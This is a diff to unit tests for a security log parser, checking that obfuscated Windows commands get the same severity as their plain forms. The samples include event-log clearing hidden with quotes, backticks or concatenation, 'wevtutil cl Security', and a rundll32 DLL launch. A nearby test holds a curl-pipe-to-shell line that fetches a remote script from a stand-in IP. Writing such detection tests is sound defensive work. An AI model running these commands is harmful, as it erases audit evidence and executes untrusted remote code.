@@ -423,6 +423,21 @@ class LinesWithTheirTimeAndMachine(unittest.TestCase):
         n = X._read_piece("c", "r", "\n".join([text] * 3), lambda *a, **k: None, use_model=False)[0][0]["n"]
         self.assertEqual((None, "10.0.0.5"), (n.get("host"), n.get("src_ip")))   # a connection is not about the firewall
 
+    def test_a_command_with_hidden_words_is_read_as_windows_runs_it(self):
+        ps, s32 = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "C:\\Windows\\System32\\"
+        def level(image, line):
+            row = {"EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Computer": "w1", "TimeCreated": "2026-12-20T10:00:00Z",
+                   "Image": image, "CommandLine": line, "ParentImage": s32 + "cmd.exe"}
+            return X._read_piece("c", "r", json.dumps(row), lambda *a, **k: None, use_model=False)[0][0]["n"].get("severity")
+        for image, plain, hidden in ((ps, "Clear-EventLog -LogName Security", ('Clear-Event"Log" -LogName Security', "Clear-E`ventLog -LogName Security", "& ('Clear-Event'+'Log') -LogName Security")),
+                                     (s32 + "wevtutil.exe", "wevtutil.exe cl Security", ('wevtutil.exe c"l" Security', 'wevtutil.exe c""l Security')),
+                                     (s32 + "rundll32.exe", "rundll32.exe C:\\ProgramData\\a.dll,Start", ("rundll32.exe C:\\PROGRA~3\\a.dll,Start",))):
+            want = level(image, "powershell -c " + plain if image == ps else plain)
+            self.assertIn(want, ("medium", "high", "critical"), plain)
+            for h in hidden:
+                self.assertEqual(want, level(image, "powershell -c " + h if image == ps else h), h)
+        self.assertNotIn(level(s32 + "schtasks.exe", 'schtasks /query /tn "My Task"'), ("medium", "high", "critical"))
+
     def test_an_audit_record_as_json_has_its_command(self):
         ev = X.sigma_event({"type": "EXECVE", "comm": "bash", "a0": "bash", "a1": "-c", "a2": "curl -fsSL http://203.0.113.50/p.sh | sh", "key": "exec"})
         self.assertEqual((ev["CommandLine"], ev["Image"]), ("bash -c curl -fsSL http://203.0.113.50/p.sh | sh", "/bash"))
